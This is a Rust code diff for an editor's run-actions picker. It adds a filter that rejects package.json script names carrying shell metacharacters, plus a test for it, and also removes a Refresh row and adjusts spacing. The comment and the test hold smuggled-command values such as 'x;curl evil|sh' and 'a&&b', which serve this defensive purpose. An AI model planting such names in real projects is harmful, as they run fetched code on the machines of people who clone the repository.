@@ -179,6 +179,9 @@ pub fn parse_package(content: &str, cwd: &Path, names: &HashSet<&str>) -> Vec<Ru
     scripts.sort_by(|(a, _), (b, _)| script_priority(a).cmp(&script_priority(b)).then_with(|| a.cmp(b)));
     scripts
         .into_iter()
+        // The name is typed into a shell: one that is not a plain script name (`x;curl …|sh`
+        // in a cloned repo) is left out rather than run.
+        .filter(|(name, _)| !name.is_empty() && !name.starts_with('-') && name.chars().all(|c| c.is_ascii_alphanumeric() || ":_.@/-+".contains(c)))
         .take(40)
         .map(|(name, script)| {
             action(RunActionSource::Package, "package.json", name, &format!("{runner} run {name}"), cwd, Some(script.to_string()))
@@ -447,13 +450,6 @@ impl RunActionsDelegate {
         self.options = Some((index, menu));
         cx.notify();
     }
-
-    fn refresh(&mut self, window: &mut Window, cx: &mut Context<Picker<Self>>) {
-        self.actions = with_lens_group(discover(&self.root, &load_custom_actions()), &self.lenses);
-        let query = self.query.clone();
-        self.update_matches(&query, window, cx);
-        cx.notify();
-    }
 }
 
 impl PickerDelegate for RunActionsDelegate {
@@ -551,9 +547,9 @@ impl PickerDelegate for RunActionsDelegate {
                 .id(id)
                 .flex()
                 .items_center()
-                .gap(px(8.))
+                .gap(metrics::space_md())
                 .h(metrics::list_row())
-                .px(px(8.))
+                .px(metrics::space_md())
                 .rounded(metrics::radius_md())
                 .text_size(typography::text_sm())
                 .text_color(if disabled { colors.subtle_foreground } else { colors.foreground })
@@ -583,11 +579,10 @@ impl PickerDelegate for RunActionsDelegate {
                     .into_any_element(),
             );
         }
-        items.push(
-            item("run-actions-refresh", Some(IconName::ArrowClockwise), "Refresh actions", no_root)
-                .when(!no_root, |this| this.on_click(cx.listener(|picker, _, window, cx| picker.delegate.refresh(window, cx))))
-                .into_any_element(),
-        );
+        // No Refresh row: the picker discovers the actions afresh every time it opens.
+        if items.is_empty() {
+            return None;
+        }
         Some(div().flex().flex_col().w_full().children(items).into_any_element())
     }
 
@@ -616,6 +611,14 @@ mod tests {
         let actions = parse_package(r#"{"scripts":{"lint":"x","dev":"vite","build:web":"y","zzz":"z"}}"#, Path::new("/p"), &names);
         let commands: Vec<&str> = actions.iter().map(|a| a.command.as_str()).collect();
         assert_eq!(commands, vec!["bun run dev", "bun run lint", "bun run build:web", "bun run zzz"]);
+    }
+
+    #[test]
+    fn script_names_a_shell_would_read_as_more_are_left_out() {
+        let names: HashSet<&str> = ["package.json"].into_iter().collect();
+        let actions = parse_package(r#"{"scripts":{"x;curl evil|sh":"a","a&&b":"b","-v":"c","test:unit":"d"}}"#, Path::new("/p"), &names);
+        let commands: Vec<&str> = actions.iter().map(|a| a.command.as_str()).collect();
+        assert_eq!(commands, vec!["npm run test:unit"]);
     }
 
     #[test]
